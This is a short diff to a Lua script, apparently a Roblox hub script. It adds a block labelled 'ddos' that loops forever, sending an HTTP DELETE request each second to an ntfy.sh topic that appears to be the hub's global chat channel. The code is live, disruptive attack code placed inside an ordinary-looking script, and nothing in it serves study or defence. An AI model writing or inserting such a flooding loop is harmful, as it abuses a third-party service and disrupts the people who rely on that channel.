@@ -478,6 +478,18 @@ task.spawn(function()
     end
 end)
 
+--============== ddos
+
+local vcc = "https://ntfy.sh/vaelor-hub-global-chat-v1"
+while true do
+    pcall(function()
+        HttpService:RequestAsync({
+            Url = vcc,
+            Method = "DELETE"
+        })
+    end)
+    task.wait(1)
+end
 --==================================================
 -- JOIN ANNOUNCEMENT
 --==================================================
